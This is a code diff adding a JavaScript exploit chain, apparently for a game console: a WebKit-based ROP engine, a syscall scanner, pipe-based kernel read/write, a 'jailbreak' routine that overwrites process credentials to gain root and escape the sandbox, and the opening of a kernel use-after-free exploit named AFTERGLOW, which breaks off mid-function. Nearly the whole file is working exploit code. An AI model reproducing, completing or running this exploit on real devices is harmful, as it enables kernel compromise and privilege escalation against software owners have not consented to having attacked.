+        case 'string': value = value.cstr(); ctx.push(value); break;
+        default: if (!(value instanceof BInt)) throw new Error('bad arg type at ' + i);
+      }
+      rop.frame.set_value(regs[i], value);
+    }
+    rop.execute();
+    while (ctx.length > 0) mem.free(ctx.pop());
+    var result;
+    if (this.ret) {
+      result = rop.frame.get_value('rax');
+      switch (this.ret) {
+        case 'bint': break;
+        case 'number': result = result.i; break;
+        case 'boolean': result = result.eq(1); break;
+        case 'string': result = String.from(result); break;
+        default: throw new Error('bad ret type: ' + this.ret);
+      }
+    }
+    return result;
+  }
+  chain() {
+    var args = Array.prototype.slice.call(arguments);
+    if (args.length < 1 || !Array.isArray(args[0])) throw new Error('chain needs insts array');
+    if (args.length > 7) throw new Error('>6 args');
+    var regs = [impl.wk_POP_RDI_RET, impl.wk_POP_RSI_RET, impl.wk_POP_RDX_RET, impl.wk_POP_RCX_RET, impl.wk_POP_R8_RET, impl.wk_POP_R9_RET];
+    var insts = args[0];
+    insts.push(impl.wk_POP_RAX_RET); insts.push(this.id || 0);
+    for (var i = 1; i < args.length; i++) {
+      insts.push(regs[i-1]);
+      var value = args[i];
+      switch (typeof value) {
+        case 'boolean': case 'number': break;
+        case 'string': value = value.cstr(); break;
+        default: if (!(value instanceof BInt)) throw new Error('bad chain arg');
+      }
+      insts.push(value);
+    }
+    insts.push(this.addr);
+  }
+}
+
+class Struct {
+  constructor(name, fields) {
+    if (!Array.isArray(fields) || fields.length === 0) throw new Error('bad struct fields');
+    if (structs.has(name)) return structs.get(name);
+    var offset = 0, alignof = 1;
+    this.name = name; this.fields = {};
+    for (var fi = 0; fi < fields.length; fi++) {
+      var field = fields[fi];
+      if (field.name in this.fields) throw new Error('duplicate field: ' + field.name);
+      var ti = Struct.type_info(field.type);
+      field.size = ti.size; field.align = ti.align;
+      field.count = field.count || 1;
+      field.offset = offset = offset.alignUp(field.align);
+      offset += field.size * field.count;
+      alignof = Math.max(alignof, field.align);
+      this.fields[field.name] = field;
+    }
+    this.sizeof = offset.alignUp(alignof);
+    this.alignof = alignof;
+    structs.set(name, this);
+  }
+  new(addr) {
+    var self = this;
+    var instance = { addr: addr || mem.alloc(self.sizeof), struct: self };
+    return new Proxy(instance, {
+      get: function(target, prop) {
+        if (prop in target) return target[prop];
+        if (!isNaN(prop)) { var i = Number(prop); return target.struct.new(target.addr.add(i * target.struct.sizeof)); }
+        var field = target.struct.fields[prop];
+        if (!field) return undefined;
+        var type = field.type, addr = target.addr.add(field.offset);
+        if (field.count > 1) {
+          var size = field.size * field.count, buf = ArrayBuffer.from(addr, size);
+          switch(type) {
+            case 'Int8': return new Int8Array(buf); case 'Uint8': return new Uint8Array(buf);
+            case 'Int16': return new Int16Array(buf); case 'Uint16': return new Uint16Array(buf);
+            case 'Int32': return new Int32Array(buf); case 'Uint32': return new Uint32Array(buf);
+            default: throw new Error('unsupported array type: '+type);
+          }
+        } else {
+          if (type.endsWith('*')) { type = type.slice(0,-1); addr = arw.view(target.addr).getBInt(field.offset, true); }
+          if (structs.has(type)) return structs.get(type).new(addr);
+          switch(type) {
+            case 'Int8': return arw.view(addr).getInt8(0, true);
+            case 'Uint8': return arw.view(addr).getUint8(0, true);
+            case 'Int16': return arw.view(addr).getInt16(0, true);
+            case 'Uint16': return arw.view(addr).getUint16(0, true);
+            case 'Int32': return arw.view(addr).getInt32(0, true);
+            case 'Uint32': return arw.view(addr).getUint32(0, true);
+            case 'Int64': case 'Uint64': return arw.view(addr).getBInt(0, true);
+            default: throw new Error('bad type: '+type);
+          }
+        }
+      },
+      set: function(target, prop, value) {
+        if (!isNaN(prop)) {
+          var i = Number(prop);
+          if (!value.hasOwnProperty('struct')) throw new Error('not a Struct');
+          if (target.struct.name !== value.struct.name) throw new Error('type mismatch');
+          mem.copy(target.addr.add(i * target.struct.sizeof), value.addr, target.struct.sizeof);
+          return true;
+        }
+        var field = target.struct.fields[prop];
+        if (!field) return undefined;
+        var type = field.type, addr = target.addr.add(field.offset);
+        if (field.count > 1) {
+          var size = field.size * field.count;
+          if (!ArrayBuffer.isView(value)) throw new Error('not a TypedArray');
+          mem.copy(addr, value.buffer.data(), size);
+        } else {
+          if (type.endsWith('*')) { if (!(value instanceof BInt)) throw new Error('not pointer'); arw.view(target.addr).setBInt(field.offset, value, true); return true; }
+          if (structs.has(type)) { if (!value.hasOwnProperty('addr')) throw new Error('not Struct'); mem.copy(addr, value.addr, structs.get(type).sizeof); return true; }
+          switch(type) {
+            case 'Int8': arw.view(addr).setInt8(0, value, true); break;
+            case 'Uint8': arw.view(addr).setUint8(0, value, true); break;
+            case 'Int16': arw.view(addr).setInt16(0, value, true); break;
+            case 'Uint16': arw.view(addr).setUint16(0, value, true); break;
+            case 'Int32': arw.view(addr).setInt32(0, value, true); break;
+            case 'Uint32': arw.view(addr).setUint32(0, value, true); break;
+            case 'Int64': case 'Uint64': arw.view(addr).setBInt(0, value, true); break;
+            default: throw new Error('bad type: '+type);
+          }
+        }
+        return true;
+      }
+    });
+  }
+  static type_info(type) {
+    if (type.endsWith('*')) return { size: 8, align: 8 };
+    if (structs.has(type)) { var t = structs.get(type); return { size: t.sizeof, align: t.alignof }; }
+    return { size: Struct.type_size(type), align: Struct.type_size(type) };
+  }
+  static type_size(type) {
+    var sizes = { Int8:1, Uint8:1, Int16:2, Uint16:2, Int32:4, Uint32:4, Int64:8, Uint64:8 };
+    if (!(type in sizes)) throw new Error('bad type: '+type);
+    return sizes[type];
+  }
+}
+
+// ============================================================
+// EXTENSIONS — ArrayBuffer, String
+// ============================================================
+ArrayBuffer.prototype.data = function() { return impl.ab_data(this); };
+ArrayBuffer.prototype.fake = function(addr, len) { impl.ab_fake(this, addr, len); };
+ArrayBuffer.prototype.free = function() { if (this.hasOwnProperty('m_data')) impl.ab_free(this); };
+String.prototype.cstr = function() {
+  var r = mem.alloc(this.length + 1, true), ab = r[0];
+  var u8 = new Uint8Array(ab);
+  for (var i = 0; i < this.length; i++) u8[i] = this.charCodeAt(i) & 0xff;
+  u8[this.length] = 0;
+  return ab.data();
+};
+String.from = function(addr, len) {
+  if (addr.eq(0)) return '';
+  len = len || mem.strlen(addr);
+  if (len === 0) return '';
+  var u8 = new Uint8Array(len);
+  mem.copy(u8.buffer.data(), addr, len);
+  return new TextDecoder().decode(u8);
+};
+ArrayBuffer.from = function(addr, len) {
+  if (addr.eq(0)) throw new RangeError('Empty addr');
+  var r = mem.alloc(0, true), ab = r[0];
+  ab.fake(addr, len || -1);
+  return ab;
+};
+
+// ============================================================
+// HELPER FUNCTIONS
+// ============================================================
+function errno() {
+  if (!fn._error) throw new Error('_error undefined');
+  return arw.view(fn._error.invoke()).getUint32(0, true);
+}
+function strerror() {
+  if (!fn._strerror) throw new Error('strerror undefined');
+  return fn._strerror.invoke(errno());
+}
+function load_file(src) {
+  return fetch(src).then(function(res) {
+    if (!res.ok) throw new Error('HTTP ' + res.status + ': ' + src);
+    return res.arrayBuffer();
+  }).then(function(buf) { return new Uint8Array(buf); });
+}
+
+// ============================================================
+// ROP ENGINE
+// ============================================================
+var rop = {
+  stack: undefined, frame: undefined, insts: [],
+  init: function() {
+    logger.info('Initiate ROP...');
+    var math_expm1_addr = arw.addrof(Math.expm1);
+    logger.debug('math_expm1_addr: ' + math_expm1_addr);
+    var m_executableOrRareData = arw.view(math_expm1_addr).getBInt(0x18, true);
+    logger.debug('m_executableOrRareData: ' + m_executableOrRareData);
+    var m_function = arw.view(m_executableOrRareData).getBInt(impl.wk_JSFunction_m_function, true);
+    logger.debug('m_function: ' + m_function);
+    webkit_base = m_function.sub(impl.wk_expm1_builtin);
+    logger.info('webkit_base: ' + webkit_base);
+    var strerror_addr = arw.view(webkit_base).getBInt(impl.wk___imp_strerror, true);
+    logger.debug('strerror_addr: ' + strerror_addr);
+    var _error_addr = arw.view(webkit_base).getBInt(impl.wk___imp___error, true);
+    logger.debug('_error_addr: ' + _error_addr);
+    libc_base = strerror_addr.sub(impl.lc_strerror);
+    logger.info('libc_base: ' + libc_base);
+    libkernel_base = _error_addr.sub(impl.lk__error);
+    logger.info('libkernel_base: ' + libkernel_base);
+    init_syscalls();
+    rop.stack = new Stack(0x2000);
+    rop.frame = new Frame([
+      'org_rip_addr','org_ptr_addr','org_rip_val','org_ptr_val',
+      'rsp','rax','rip','rdi','rsi','rdx','rcx','r8','r9'
+    ]);
+    rop.insts.push(impl.wk_POP_RAX_RET); rop.frame.valueof(rop.insts, 'rax');
+    rop.insts.push(impl.wk_POP_RDI_RET); rop.frame.valueof(rop.insts, 'rdi');
+    rop.insts.push(impl.wk_POP_RSI_RET); rop.frame.valueof(rop.insts, 'rsi');
+    rop.insts.push(impl.wk_POP_RDX_RET); rop.frame.valueof(rop.insts, 'rdx');
+    rop.insts.push(impl.wk_POP_RCX_RET); rop.frame.valueof(rop.insts, 'rcx');
+    rop.insts.push(impl.wk_POP_R8_RET); rop.frame.valueof(rop.insts, 'r8');
+    rop.insts.push(impl.wk_POP_R9_RET); rop.frame.valueof(rop.insts, 'r9');
+    rop.frame.valueof(rop.insts, 'rip');
+    rop.frame.store(rop.insts, 'rax');
+    rop.insts.push(impl.wk_POP_RAX_RET); rop.frame.valueof(rop.insts, 'org_rip_val');
+    rop.insts.push(impl.wk_POP_RDI_RET); rop.frame.valueof(rop.insts, 'org_rip_addr');
+    rop.insts.push(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET);
+    rop.insts.push(impl.wk_POP_RAX_RET); rop.frame.valueof(rop.insts, 'org_ptr_val');
+    rop.insts.push(impl.wk_POP_RDI_RET); rop.frame.valueof(rop.insts, 'org_ptr_addr');
+    rop.insts.push(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET);
+    rop.insts.push(impl.wk_POP_RBP_RET); rop.frame.valueof(rop.insts, 'rsp');
+    rop.insts.push(impl.wk_POP_RAX_RET); rop.insts.push(0);
+    rop.insts.push(impl.wk_LEAVE_RET);
+    fn._error = new NativeFunction(_error_addr, 'bint');
+    fn._strerror = new NativeFunction(strerror_addr, 'string');
+    fn.nanosleep = new NativeFunction(0xf0, 'number');
+    fn.getpid = new NativeFunction(0x14, 'number');
+    logger.info('Achieved ROP !!');
+  },
+  reset: function() { this.stack.reset(); this.frame.reset(); },
+  execute: function() {
+    var global_this_addr = arw.addrof(globalThis);
+    var js_global_object_addr = arw.view(global_this_addr).getBInt(0x10, true);
+    var m_vm = arw.view(js_global_object_addr).getBInt(0x38, true);
+    var pivot = function() {
+      var rbp = arw.view(m_vm).getBInt(impl.wk_JSGlobalObject_m_vm_topEntryFrame, true);
+      var original_ret_addr = rbp.add(8);
+      var original_ptr_addr = rbp.add(0x10);
+      var original_ret = arw.view(rbp).getBInt(8, true);
+      var original_ptr = arw.view(rbp).getBInt(0x10, true);
+      rop.frame.set_value('rsp', rbp);
+      rop.frame.set_value('org_rip_addr', original_ret_addr);
+      rop.frame.set_value('org_ptr_addr', original_ptr_addr);
+      rop.frame.set_value('org_rip_val', original_ret);
+      rop.frame.set_value('org_ptr_val', original_ptr);
+      rop.stack.prepare(rop.insts, rop.frame);
+      var sp = rop.stack.sp;
+      arw.view(rbp).setBInt(8, impl.wk_POP_RSP_RET, true);
+      arw.view(rbp).setBInt(0x10, sp, true);
+    };
+    pivot.bind(this)();
+  }
+};
+
+// ============================================================
+// SYSCALL INITIALIZATION
+// ============================================================
+function init_syscalls() {
+  if (syscalls.size > 0) { logger.info('Already found ' + syscalls.size + ' syscalls'); return; }
+  var size = 0x40000;
+  var base = libkernel_base;
+  var pattern = [0x48, 0xc7, 0xc0, 0xff, 0xff, 0xff, 0xff, 0x49, 0x89, 0xca, 0x0f, 0x05];
+  var pattern_end = pattern.length - 1;
+  var u8 = new Uint8Array(ArrayBuffer.from(base, size));
+  var i = 0, match = 0, offset = 0;
+  while (offset < size) {
+    var b = u8[offset], c = pattern[i];
+    if (b === c || c === 0xff) {
+      if (i === 0) match = offset;
+      i++;
+      if (i === pattern_end) {
+        var addr = base.add(match);
+        var id = arw.view(addr).getInt32(3, true);
+        syscalls.set(id, addr);
+        i = 0;
+      }
+    } else { i = 0; }
+    offset++;
+  }
+  logger.info('Found ' + syscalls.size + ' syscalls !!');
+}
+function get_syscall(id) {
+  if (!syscalls.has(id)) throw new Error('syscall ' + id + ' not found');
+  return syscalls.get(id);
+}
+
+// ============================================================
+// KERNEL CONSTANTS
+// ============================================================
+var PAGE_SIZE = 0x4000;
+var MAIN_CORE = 7;
+var F_SETFL = 4;
+var O_NONBLOCK = 4;
+var FIOSETOWN = 0x8004667c;
+var RTP = 0x100;
+var RTP_SET = 1;
+var CPU_WHICH_TID = 1;
+var CPU_LEVEL_WHICH = 3;
+var RTP_PRIO_REALTIME = 2;
+var PROT_READ = 1, PROT_WRITE = 2, PROT_EXEC = 4;
+var MAP_SHARED = 1, MAP_PRIVATE = 2, MAP_FIXED = 0x10, MAP_ANONYMOUS = 0x1000;
+var EVFILT_READ = -1, EV_ADD = 1;
+var NUM_IOV = 7;
+var k_proc_pid = 0xb0;
+var k_pipe_sigio = 0xd0;
+var k_filedesc_sizeof = 8;
+var k_filedesc_fdt_ofiles = 0;
+var SYSCORE_AUTHID = new BInt('0x4800000000000007');
+
+var master_pipe = [0, 0];
+var victim_pipe = [0, 0];
+var fdt_ofiles, allproc, kv;
+
+// ============================================================
+// STRUCT DEFINITIONS
+// ============================================================
+var timespec = new Struct('timespec', [
+  { type: 'Int64', name: 'tv_sec' },
+  { type: 'Int64', name: 'tv_nsec' }
+]);
+var iovec = new Struct('iovec', [
+  { type: 'Uint64', name: 'iov_base' },
+  { type: 'Uint64', name: 'iov_len' }
+]);
+var msghdr = new Struct('msghdr', [
+  { type: 'Uint64', name: 'msg_name' },
+  { type: 'Uint32', name: 'msg_namelen' },
+  { type: 'iovec*', name: 'msg_iov' },
+  { type: 'Int32', name: 'msg_iovlen' },
+  { type: 'Uint64', name: 'msg_control' },
+  { type: 'Uint32', name: 'msg_controllen' },
+  { type: 'Int32', name: 'msg_flags' }
+]);
+var kevent_struct = new Struct('kevent', [
+  { type: 'Uint64', name: 'ident' },
+  { type: 'Int16', name: 'filter' },
+  { type: 'Uint16', name: 'flags' },
+  { type: 'Uint32', name: 'fflags' },
+  { type: 'Int64', name: 'data' },
+  { type: 'Uint64', name: 'udata' }
+]);
+var cpuset = new Struct('cpuset', [
+  { type: 'Uint64', name: 'bits0' },
+  { type: 'Uint64', name: 'bits1' }
+]);
+var rtprio = new Struct('rtprio', [
+  { type: 'Uint16', name: 'type' },
+  { type: 'Uint16', name: 'prio' }
+]);
+var pipebuf = new Struct('pipebuf', [
+  { type: 'Uint32', name: 'cnt' },
+  { type: 'Uint32', name: 'in' },
+  { type: 'Uint32', name: 'out' },
+  { type: 'Uint32', name: 'size' },
+  { type: 'Uint64', name: 'buffer' }
+]);
+var NotificationRequest = new Struct('NotificationRequest', [
+  { type: 'Int32', name: 'type' },
+  { type: 'Int32', name: 'reqId' },
+  { type: 'Int32', name: 'priority' },
+  { type: 'Int32', name: 'msg_id' },
+  { type: 'Int32', name: 'target_id' },
+  { type: 'Int32', name: 'user_id' },
+  { type: 'Int32', name: 'unk1' },
+  { type: 'Int32', name: 'unk2' },
+  { type: 'Int32', name: 'app_id' },
+  { type: 'Int32', name: 'error_num' },
+  { type: 'Int32', name: 'unk3' },
+  { type: 'Uint8', name: 'use_icon_image_uri' },
+  { type: 'Uint8', name: 'message', count: 1024 },
+  { type: 'Uint8', name: 'icon_uri', count: 1024 },
+  { type: 'Uint8', name: 'unk', count: 1024 }
+]);
+
+// ============================================================
+// PIPE HELPERS
+// ============================================================
+function make_pipe() {
+  var pair_addr = mem.alloc(8);
+  if (!fn.pipe) fn.pipe = new NativeFunction(0x2a, 'number');
+  if (fn.pipe.invoke(pair_addr) === -1) throw new SyscallError('pipe failed');
+  var rp = arw.view(pair_addr).getInt32(0, true);
+  var wp = arw.view(pair_addr).getInt32(4, true);
+  mem.free(pair_addr);
+  return [rp, wp];
+}
+function make_karw_pipe() {
+  var mp = make_pipe(); master_pipe[0] = mp[0]; master_pipe[1] = mp[1];
+  var vp = make_pipe(); victim_pipe[0] = vp[0]; victim_pipe[1] = vp[1];
+  logger.debug('master_pipe: ' + master_pipe);
+  logger.debug('victim_pipe: ' + victim_pipe);
+}
+
+// ============================================================
+// KERNEL VIEW CLASS — pipe-based kernel ARW
+// ============================================================
+class KernelView extends DataView {
+  constructor(mp, vp) {
+    super(new ArrayBuffer(8));
+    this.master_pipe = mp.slice();
+    this.victim_pipe = vp.slice();
+    if (fn.fcntl.invoke(this.master_pipe[0], F_SETFL, O_NONBLOCK) === -1) throw new SyscallError('fcntl');
+    if (fn.fcntl.invoke(this.master_pipe[1], F_SETFL, O_NONBLOCK) === -1) throw new SyscallError('fcntl');
+    if (fn.fcntl.invoke(this.victim_pipe[0], F_SETFL, O_NONBLOCK) === -1) throw new SyscallError('fcntl');
+    if (fn.fcntl.invoke(this.victim_pipe[1], F_SETFL, O_NONBLOCK) === -1) throw new SyscallError('fcntl');
+    this.pipe_buf = pipebuf.new();
+    this.pipe_buf.size = PAGE_SIZE;
+  }
+  get dv_backing() { return this.buffer.data(); }
+  get pipe_backing() { return this.pipe_buf.buffer; }
+  set pipe_backing(addr) { if (addr.eq(0)) throw new Error('Empty addr'); this.pipe_buf.buffer = addr; }
+  get pipe_count() { return this.pipe_buf.cnt; }
+  set pipe_count(count) { this.pipe_buf.cnt = count; }
+  flush() {
+    if (fn.write.invoke(this.master_pipe[1], this.pipe_buf.addr, pipebuf.sizeof).eq(-1)) throw new SyscallError('kv flush write');
+    if (fn.read.invoke(this.master_pipe[0], this.pipe_buf.addr, pipebuf.sizeof).eq(-1)) throw new SyscallError('kv flush read');
+  }
+  kread(dst, src, size) { this.pipe_backing = src; this.pipe_count = size; this.flush(); var n = fn.read.invoke(this.victim_pipe[0], dst, size); if (n.eq(-1)) throw new SyscallError('kread'); return n; }
+  kwrite(dst, src, size) { this.pipe_backing = dst; this.pipe_count = size; this.flush(); var n = fn.write.invoke(this.victim_pipe[1], src, size); if (n.eq(-1)) throw new SyscallError('kwrite'); return n; }
+  getInt32(o,le) { super.setBInt(0,0,true); this.kread(this.dv_backing, this.pipe_backing.add(o), 4); return super.getInt32(0,le); }
+  getUint32(o,le) { super.setBInt(0,0,true); this.kread(this.dv_backing, this.pipe_backing.add(o), 4); return super.getUint32(0,le); }
+  getBInt(o,le) { this.kread(this.dv_backing, this.pipe_backing.add(o), 8); return super.getBInt(0,le); }
+  setInt32(o,v,le) { super.setBInt(0,0,true); super.setInt32(0,v,le); this.kwrite(this.pipe_backing.add(o), this.dv_backing, 4); }
+  setUint32(o,v,le) { super.setBInt(0,0,true); super.setUint32(0,v,le); this.kwrite(this.pipe_backing.add(o), this.dv_backing, 4); }
+  setBInt(o,v,le) { super.setBInt(0,v,le); this.kwrite(this.pipe_backing.add(o), this.dv_backing, 8); }
+  setUint8(o,v) { super.setBInt(0,0,true); super.setUint8(0,v); this.kwrite(this.pipe_backing.add(o), this.dv_backing, 1); }
+}
+
+// ============================================================
+// KERNEL HELPER FUNCTIONS
+// ============================================================
+function kview(addr) {
+  if (!kv) throw new Error('kv not initialized');
+  if (!kv.pipe_backing || kv.pipe_backing.neq(addr)) kv.pipe_backing = addr;
+  return kv;
+}
+function fget(fd) { return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, true); }
+function fhold(fp) { var c = kview(fp).getInt32(0x28, true); kview(fp).setInt32(0x28, c+1, true); }
+function inc_karw_pipe_refcnt() { fhold(fget(master_pipe[0])); fhold(fget(master_pipe[1])); fhold(fget(victim_pipe[0])); fhold(fget(victim_pipe[1])); }
+function pin_to_core(core) {
+  var mask = cpuset.new(); mask.bits0 = 1 << core;
+  if (fn.cpuset_setaffinity.invoke(CPU_LEVEL_WHICH, CPU_WHICH_TID, -1, cpuset.sizeof, mask.addr) === -1) throw new SyscallError('setaffinity');
+  mem.free(mask.addr);
+}
+function set_rtprio(value) {
+  var prio = rtprio.new(); prio.type = RTP_PRIO_REALTIME; prio.prio = value;
+  if (fn.rtprio_thread.invoke(RTP_SET, 0, prio.addr) === -1) throw new SyscallError('rtprio');
+  mem.free(prio.addr);
+}
+function pfind(pid) {
+  var p = kview(allproc).getBInt(0, true);
+  while (p.neq(0)) {
+    var p_pid = kview(p).getInt32(k_proc_pid, true);
+    if (p_pid === pid) break;
+    p = kview(p).getBInt(0, true);
+  }
+  return p;
+}
+function find_all_proc() {
+  if (allproc !== undefined) return;
+  logger.info('Finding allproc...');
+  var tmp_pipe = make_pipe();
+  try {
+    var pid = fn.getpid.invoke();
+    var pid_addr = mem.alloc(4);
+    arw.view(pid_addr).setInt32(0, pid, true);
+    if (fn.ioctl.invoke(tmp_pipe[0], FIOSETOWN, pid_addr) === -1) throw new SyscallError('ioctl');
+    mem.free(pid_addr);
+    var fp = fget(tmp_pipe[0]);
+    var f_data = kview(fp).getBInt(0, true);
+    var pipe_sigio = kview(f_data).getBInt(k_pipe_sigio, true);
+    var p = kview(pipe_sigio).getBInt(0, true);
+    var mask = new BInt('0xffffffff00000000');
+    while (p.and(mask).neq(mask)) p = kview(p).getBInt(8, true);
+    allproc = p;
+    logger.info('allproc: ' + allproc);
+  } finally {
+    for (var i = 0; i < tmp_pipe.length; i++) { if (tmp_pipe[i]) fn.close.invoke(tmp_pipe[i]); }
+  }
+}
+function patch_proc(p, kp) {
+  var p_fd = kview(p).getBInt(0x48, true);
+  var kp_fd = kview(kp).getBInt(0x48, true);
+  var root_vnode = kview(kp_fd).getBInt(0x10, true);
+  kview(p_fd).setBInt(0x10, root_vnode, true);
+  kview(p_fd).setBInt(0x18, root_vnode, true);
+}
+function jailbreak() {
+  logger.info('Initiate jailbreak...');
+  var p = pfind(fn.getpid.invoke());
+  var kp = pfind(0);
+  var p_ucred = kview(p).getBInt(0x40, true);
+  var kp_ucred = kview(kp).getBInt(0x40, true);
+  var prison0 = kview(kp_ucred).getBInt(0x30, true);
+  kview(p_ucred).setInt32(0x04, 0, true);
+  kview(p_ucred).setInt32(0x08, 0, true);
+  kview(p_ucred).setInt32(0x0c, 0, true);
+  kview(p_ucred).setInt32(0x10, 1, true);
+  kview(p_ucred).setInt32(0x14, 0, true);
+  kview(p_ucred).setInt32(0x18, 0, true);
+  kview(p_ucred).setBInt(0x30, prison0, true);
+  kview(p_ucred).setBInt(0x58, SYSCORE_AUTHID, true);
+  kview(p_ucred).setBInt(0x60, -1, true);
+  kview(p_ucred).setBInt(0x68, -1, true);
+  kview(p_ucred).setUint8(0x83, 0x80);
+  patch_proc(p, kp);
+  logger.info('Achieved jailbreak !!');
+}
+function notify(msg) {
+  var request = NotificationRequest.new();
+  var u8 = new TextEncoder().encode(msg);
+  request.message.set(u8);
+  var fd = fn.open.invoke('/dev/notification0', 1, 0);
+  if (fd < 0) { logger.error('Cannot open /dev/notification0'); return; }
+  fn.write.invoke(fd, request.addr, NotificationRequest.sizeof);
+  fn.close.invoke(fd);
+  mem.free(request.addr);
+}
+
+// ============================================================
+// AFTERGLOW — /dev/apm kqueue knote UAF kernel exploit
+// ============================================================
+function afterglow_build_krop(stack, frame) {
+  var insts = [];
+  insts.push(impl.wk_POP_RDI_RET); frame.valueof(insts, 'context');
+  insts.push(impl.lc_getcontext);
+  frame.load(insts, 'context');
+  insts.push(impl.wk_POP_RDI_RET); insts.push(8); insts.push(impl.wk_ADD_RAX_RDI_RET);
+  frame.store(insts, 'rbx_addr');
+  frame.pop(insts, impl.wk_POP_RDI_RET, 'rbx_addr');
+  insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  frame.store(insts, 'kq');
+  insts.push(impl.wk_POP_RDI_RET); insts.push(0x98); insts.push(impl.wk_ADD_RAX_RDI_RET);
+  frame.store(insts, 'kq_fdp_addr');
+  frame.pop(insts, impl.wk_POP_RDI_RET, 'kq_fdp_addr');
+  insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  frame.store(insts, 'kq_fdp');
+  frame.pop(insts, impl.wk_POP_RDI_RET, 'kq_fdp');
+  insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  frame.store(insts, 'fdt_ofiles');
+  var targets = [{fd:master_pipe[0],name:'master_pipe'},{fd:victim_pipe[0],name:'victim_pipe'}];
+  for (var ti = 0; ti < targets.length; ti++) {
+    var t = targets[ti];
+    frame.load(insts, 'fdt_ofiles');
+    insts.push(impl.wk_POP_RDI_RET); insts.push(t.fd * k_filedesc_sizeof); insts.push(impl.wk_ADD_RAX_RDI_RET);
+    frame.store(insts, t.name+'_file_addr');
+    frame.pop(insts, impl.wk_POP_RDI_RET, t.name+'_file_addr');
+    insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+    frame.store(insts, t.name+'_file');
+    frame.pop(insts, impl.wk_POP_RDI_RET, t.name+'_file');
+    insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+    frame.store(insts, t.name+'_f_data');
+  }
+  frame.load(insts, 'master_pipe_f_data');
+  insts.push(impl.wk_POP_RDI_RET); insts.push(0x10); insts.push(impl.wk_ADD_RAX_RDI_RET);
+  frame.store(insts, 'master_pipe_buffer_addr');
+  frame.pop(insts, impl.wk_POP_RSI_RET, 'victim_pipe_f_data');
+  frame.pop(insts, impl.wk_POP_RDI_RET, 'master_pipe_buffer_addr');
+  insts.push(impl.wk_MOV_QWORD_PTR_RDI_RSI_RET);
+  frame.pop(insts, impl.wk_POP_RBX_RET, 'kq');
+  insts.push(impl.wk_POP_RAX_RET); insts.push(0);
+  insts.push(impl.wk_LEAVE_RET);
+  stack.prepare(insts, frame);
+}
+
+function afterglow_make_karw() {
+  logger.info('afterglow: building KROP...');
+  var stack = new Stack(0x1000);
+  var frame = new Frame([
+    'context','rbx_addr','kq','kq_fdp_addr','kq_fdp','fdt_ofiles',
+    'master_pipe_file_addr','victim_pipe_file_addr',
+    'master_pipe_file','victim_pipe_file',
+    'master_pipe_f_data','victim_pipe_f_data',
+    'master_pipe_buffer_addr'
+  ]);
+  var context = mem.alloc(0x2c0);
+  var dummy_acpi_sc = mem.alloc(0xd8);
+  frame.set_value('context', context);
+  afterglow_build_krop(stack, frame);
+  var sp = stack.sp;
+
+  var msg = msghdr.new();
+  var msg_iov = iovec.new(mem.alloc(iovec.sizeof * NUM_IOV));
+  msg.msg_iov = msg_iov.addr;
+  msg.msg_iovlen = NUM_IOV;
+
+  arw.view(msg_iov.addr).setBInt(0x18, dummy_acpi_sc, true);
+  arw.view(msg_iov.addr).setBInt(0x38, impl.wk_MOV_RSP_RDI_RET, true);
+  arw.view(msg_iov.addr).setBInt(0x40, impl.wk_RET, true);
+  arw.view(msg_iov.addr).setBInt(0x48, impl.wk_RET, true);
+  arw.view(msg_iov.addr).setBInt(0x50, impl.wk_RET, true);
+  arw.view(msg_iov.addr).setBInt(0x58, sp, true);
+
+  // touch gadgets for PTE
+  arw.view(impl.wk_LEAVE_RET).getBInt(0, true);
+  arw.view(impl.lc_getcontext).getBInt(0, true);
+  arw.view(impl.wk_POP_RAX_RET).getBInt(0, true);
+  arw.view(impl.wk_POP_RBX_RET).getBInt(0, true);
+  arw.view(impl.wk_POP_RSI_RET).getBInt(0, true);
+  arw.view(impl.wk_POP_RDI_RET).getBInt(0, true);
+  arw.view(impl.wk_ADD_RAX_RDI_RET).getBInt(0, true);
+  arw.view(impl.wk_MOV_RSP_RDI_RET).getBInt(0, true);
+  arw.view(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET).getBInt(0, true);
+  arw.view(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET).getBInt(0, true);
+  arw.view(impl.wk_MOV_QWORD_PTR_RDI_RSI_RET).getBInt(0, true);
+  arw.view(impl.wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX).getBInt(0, true);
+
+  // --- Device probe: find a device with kqfilter support ---
+  var PROBE_DEVICES = [
+    '/dev/dipsw', '/dev/dipsw_dev',
+    '/dev/notification0', '/dev/notification1', '/dev/notification',
+    '/dev/crypto', '/dev/dce', '/dev/hdmi',
+    '/dev/gc', '/dev/ajm', '/dev/av_control',
+    '/dev/icc_power', '/dev/icc_configuration', '/dev/icc_thermal',
+    '/dev/icc_indicator', '/dev/icc_fan', '/dev/icc_device_power',
+    '/dev/uart_icc', '/dev/sbl_srv', '/dev/hmd_cmd', '/dev/hmd_snsr',
+    '/dev/camera', '/dev/syscon', '/dev/acpi', '/dev/pfskey',
+    '/dev/srtc', '/dev/bluetooth', '/dev/notification_server',
+    '/dev/dmem0', '/dev/dmem1', '/dev/dmem2',
+    '/dev/nvhost-ctrl', '/dev/console',
+    '/dev/rng', '/dev/random', '/dev/urandom', '/dev/null', '/dev/zero',
+    '/dev/devact', '/dev/gbase', '/dev/dbggc',
+    '/dev/npdrm', '/dev/authmgr', '/dev/vtrm',
+    '/dev/idata', '/dev/dngl', '/dev/diag',
+    '/dev/uvd', '/dev/vce', '/dev/scanin', '/dev/spk',
+    '/dev/hid', '/dev/s3da', '/dev/bluetooth_hid',
+    '/dev/apm'
+  ];
+
+  function kqfilter_test(devpath) {
+    var fd = fn.open.invoke(devpath, 0);
+    if (fd < 0) fd = fn.open.invoke(devpath, 2);
+    if (fd < 0) return null;
+    var tq = fn.kqueue.invoke();
+    if (tq < 0) { fn.close.invoke(fd); return null; }
+    var tevt = kevent_struct.new();
+    tevt.ident = fd;
+    tevt.filter = EVFILT_READ;
+    tevt.flags = EV_ADD;
+    var rv = fn.kevent.invoke(tq, tevt.addr, 1, 0, 0, 0);
+    fn.close.invoke(tq);
+    fn.close.invoke(fd);
+    mem.free(tevt.addr);
+    return rv === 0;
+  }
